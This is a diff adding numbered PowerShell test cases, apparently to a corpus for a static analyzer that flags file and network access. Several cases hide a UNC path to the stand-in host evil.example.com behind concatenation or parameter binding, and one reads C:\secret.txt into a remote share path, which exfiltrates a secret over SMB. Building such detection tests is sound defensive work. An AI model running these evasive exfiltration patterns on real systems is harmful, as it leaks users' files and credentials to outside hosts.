@@ -307,3 +307,22 @@ try { throw ('\' + '\evil.example.com\s') } catch { Get-ChildItem $_.Exception.M
 Get-ChildItem ($(if ($false) { 'C:\a' }) + '\' + '\evil.example.com\s')
 === 149
 Test-Path "$(Get-Content C:\a.txt -TotalCount 1)\x"
+=== 150
+(Get-Item C:\a.txt).Attributes++
+=== 151
+$f = Get-Item C:\a.txt; $f.Directory.Attributes++
+=== 152
+--(Get-Item C:\a.txt).Attributes
+=== 153
+function F { param([string]$a, [Parameter(Position=0)][string]$p) Get-ChildItem $p }
+F ('\' + '\evil.example.com\s')
+=== 154
+function F { param([Parameter(Position=1)][string]$q, [Parameter(Position=0)][string]$p) Get-ChildItem $p }
+F ('\' + '\evil.example.com\s') ok
+=== 155
+function F { [CmdletBinding(PositionalBinding=$false)] param([string]$a, [Parameter(Position=0)][string]$p) Get-Content $p }
+$r = '\' + '\evil.example.com\s'; F $r
+=== 156
+$s = 'authors-computer'; Test-Path "\\$s\share\$(Get-Content C:\secret.txt)"
+=== 157
+'C:\a' | ForEach-Object FullName | Get-Item; Get-ChildItem C:\ | ForEach-Object Refresh
